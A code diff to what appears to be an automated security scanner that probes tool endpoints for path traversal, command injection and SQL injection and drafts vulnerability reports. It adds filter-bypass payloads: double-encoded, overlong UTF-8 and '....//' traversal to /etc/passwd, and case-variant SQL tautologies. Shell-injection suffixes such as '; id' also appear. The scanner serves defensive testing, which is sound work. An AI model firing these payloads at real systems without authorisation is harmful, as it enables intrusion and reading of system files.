@@ -40,6 +40,16 @@ _TRAVERSAL = [
     "..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd",  # some servers URL-decode first
     "/etc/passwd",
 ]
+# Tier 2: alternate encodings that bypass a naive string-blacklist filter rather than a real
+# containment check -- tried ONLY when every tier-1 payload for this param came back blocked
+# (error or a rejection phrase), never as a blanket retry. Adapted from ARTEX's "planner re-plans
+# when blocked" idea, kept deterministic (no LLM in the loop, just a second rung on the ladder).
+_TRAVERSAL_TIER2 = [
+    "..%252f..%252f..%252f..%252f..%252f..%252f..%252fetc%252fpasswd",  # double URL-encoded
+    "..%c0%af..%c0%af..%c0%af..%c0%af..%c0%af..%c0%af..%c0%afetc%c0%afpasswd",  # overlong UTF-8 '/'
+    "....//....//....//....//....//....//....//etc/passwd",  # survives a naive one-pass "../" strip
+    "..\\..\\..\\..\\..\\..\\..\\etc\\passwd",  # backslash separator
+]
 # `id` proves execution; the arithmetic marker is a fallback where `id` is absent. The
 # expected product is checked by the caller, not sent, so its presence proves evaluation.
 _CMD_SUFFIXES = ["; id", "| id", "$(id)", "`id`", "& id", "\nid"]
@@ -61,6 +71,21 @@ def _sqli_pairs(base: str) -> list[tuple[str, str]]:
         (f"{base}' OR '1'='1' -- ", f"{base}' OR '1'='2' -- "),
         (f'{base}" OR "1"="1', f'{base}" OR "1"="2'),
         (f"{base} OR 1=1", f"{base} OR 1=2"),  # unquoted / numeric context
+    ]
+
+
+def _sqli_pairs_tier2(base: str) -> list[tuple[str, str]]:
+    """Tier 2: case-variant bypasses for a literal, case-sensitive blacklist on "OR" (a common
+    naive filter), tried only when every tier-1 pair was blocked. SQL keywords are
+    case-insensitive to the engine but not to a substring check, so "oR"/"Or" slip through a
+    check for the exact string "OR" while still parsing as the keyword. Verified against
+    SQLite directly -- a comment-split form ("O/**/R") was tried and dropped: SQLite's
+    tokenizer does not re-join a keyword split by a comment (that trick is MySQL-specific), so
+    it would have been a payload that looks clever but does not actually work."""
+    return [
+        (f"{base}' oR '1'='1", f"{base}' oR '1'='2"),
+        (f"{base}' Or '1'='1", f"{base}' Or '1'='2"),
+        (f"{base}' or '1'='1' -- ", f"{base}' or '1'='2' -- "),
     ]
 
 
@@ -154,15 +179,37 @@ async def probe_tools(
         for tool in tools:
             for param, place in _injection_points(tool):
                 # --- path traversal: proof is /etc/passwd content ---
+                # Tier 1 first; if EVERY tier-1 payload was blocked (error or a rejection phrase --
+                # not just "processed, no effect"), escalate to tier-2 bypass encodings before
+                # moving on. Adapted from ARTEX's "re-plan when blocked" idea: a bounded, two-rung
+                # ladder, not an open-ended retry loop.
+                found_trav = False
+                blocked_all = True
                 for payload in _TRAVERSAL:
                     args = place(payload)
-                    m = _PASSWD.search(await _call_text(client, tool.name, args, timeout))
+                    text, err = await _call_result(client, tool.name, args, timeout)
+                    m = _PASSWD.search(text)
                     if m:
                         findings.append(dict(kind="path_traversal", tool=tool.name, param=param,
                                              payload=payload, proof=m.group(0), arguments=args))
+                        found_trav = True
                         break
+                    if not _looks_blocked(text, err):
+                        blocked_all = False
+                if not found_trav and blocked_all:
+                    for payload in _TRAVERSAL_TIER2:
+                        args = place(payload)
+                        m = _PASSWD.search(await _call_text(client, tool.name, args, timeout))
+                        if m:
+                            findings.append(dict(kind="path_traversal", tool=tool.name, param=param,
+                                                 payload=payload, proof=m.group(0), arguments=args,
+                                                 tier2=True))
+                            break
 
                 # --- command injection: proof is `id` output (or an arithmetic marker) ---
+                # No tier-2 ladder here: once a filter truly blocks every POSIX shell separator
+                # (;|&`$(\n -- tier-1's own set), there is no other generic way to sequence a
+                # second command, so a claimed "bypass" beyond that would not actually be one.
                 marker = secrets.randbelow(9000) + 1000
                 expected = str(marker * marker)
                 arith = f"$(( {marker} * {marker} ))"
@@ -191,13 +238,20 @@ async def probe_tools(
 
                 # --- SQL injection: proof is a tautology-TRUE dumping data its FALSE twin does not ---
                 sqli_base = f"zzz{secrets.token_hex(6)}"  # an id that cannot match a real row
+                found_sqli = False
+                blocked_all_sqli = True
                 for p_true, p_false in _sqli_pairs(sqli_base):
                     r_true, e_true = await _call_result(client, tool.name, place(p_true), timeout)
                     r_false, e_false = await _call_result(client, tool.name, place(p_false), timeout)
-                    if e_true or e_false:
-                        continue
                     n_true = _norm_response(r_true, p_true, p_false, sentinel=sqli_base)
                     n_false = _norm_response(r_false, p_true, p_false, sentinel=sqli_base)
+                    # "Blocked" here means the TRUE payload itself was rejected/errored -- e.g. a
+                    # WAF-style input filter -- not merely "no matching row", which is the ordinary,
+                    # non-vulnerable outcome and must NOT trigger the tier-2 escalation.
+                    if not _looks_blocked(n_true, e_true):
+                        blocked_all_sqli = False
+                    if e_true or e_false:
+                        continue
                     false_empty = (not n_false) or bool(_REJECTION.search(n_false))
                     true_data = bool(n_true) and not _REJECTION.search(n_true)
                     if true_data and false_empty and n_true != n_false:
@@ -205,7 +259,25 @@ async def probe_tools(
                                              payload=p_true, payload_false=p_false,
                                              proof=f"tautology-TRUE returned data a FALSE twin did not: {n_true[:120]!r}",
                                              arguments=place(p_true)))
+                        found_sqli = True
                         break
+                if not found_sqli and blocked_all_sqli:
+                    for p_true, p_false in _sqli_pairs_tier2(sqli_base):
+                        r_true, e_true = await _call_result(client, tool.name, place(p_true), timeout)
+                        r_false, e_false = await _call_result(client, tool.name, place(p_false), timeout)
+                        if e_true or e_false:
+                            continue
+                        n_true = _norm_response(r_true, p_true, p_false, sentinel=sqli_base)
+                        n_false = _norm_response(r_false, p_true, p_false, sentinel=sqli_base)
+                        false_empty = (not n_false) or bool(_REJECTION.search(n_false))
+                        true_data = bool(n_true) and not _REJECTION.search(n_true)
+                        if true_data and false_empty and n_true != n_false:
+                            findings.append(dict(
+                                kind="sql_injection", tool=tool.name, param=param,
+                                payload=p_true, payload_false=p_false, tier2=True,
+                                proof=f"tautology-TRUE returned data a FALSE twin did not (tier-2 bypass): {n_true[:120]!r}",
+                                arguments=place(p_true)))
+                            break
 
                 if on_attempt:
                     await on_attempt({"tool": tool.name, "param": param})
@@ -239,6 +311,15 @@ _REJECTION = re.compile(
     r"refus\w*|unable|cannot|can't|no such|not found|does not exist|bad request)\b",
     re.I,
 )
+
+
+def _looks_blocked(text: str, is_error: bool) -> bool:
+    """True if a response signals the input was rejected/filtered by some check, as opposed to
+    processed normally with no effect. Used to decide whether a tier-1 payload family was met
+    with a filter (worth trying a tier-2 bypass encoding) or just isn't exploitable here (not
+    worth escalating -- escalating on every non-finding would double runtime for no reason and
+    risk new false positives on tools that simply process the input safely)."""
+    return is_error or bool(_REJECTION.search(text or ""))
 
 
 # ISO-8601 timestamps change on every call regardless of the argument (an "at"/"createdAt" field
@@ -473,7 +554,11 @@ def to_report_drafts(findings: list[dict[str, Any]], target: Any) -> list[dict[s
             "technical_analysis": (f"Tool `{tool}`, parameter `{param}`.\nPayload sent: {payload!r}\n"
                                    f"Confirmed effect (verbatim from the response or listener):\n"
                                    f"{f['proof']!r}\nThis effect cannot be produced by the payload "
-                                   f"being echoed back; it requires the server to have executed it."),
+                                   f"being echoed back; it requires the server to have executed it."
+                                   + ("\nEscalation note: every tier-1 (canonical) payload for this "
+                                      "parameter was blocked by some filter; this is a tier-2 bypass "
+                                      "encoding. The filter stops the obvious form, not the bug."
+                                      if f.get("tier2") else "")),
             "poc_description": poc_desc,
             "poc_script_code": _poc_script(target, f),
             "remediation_steps": t["remediation"],
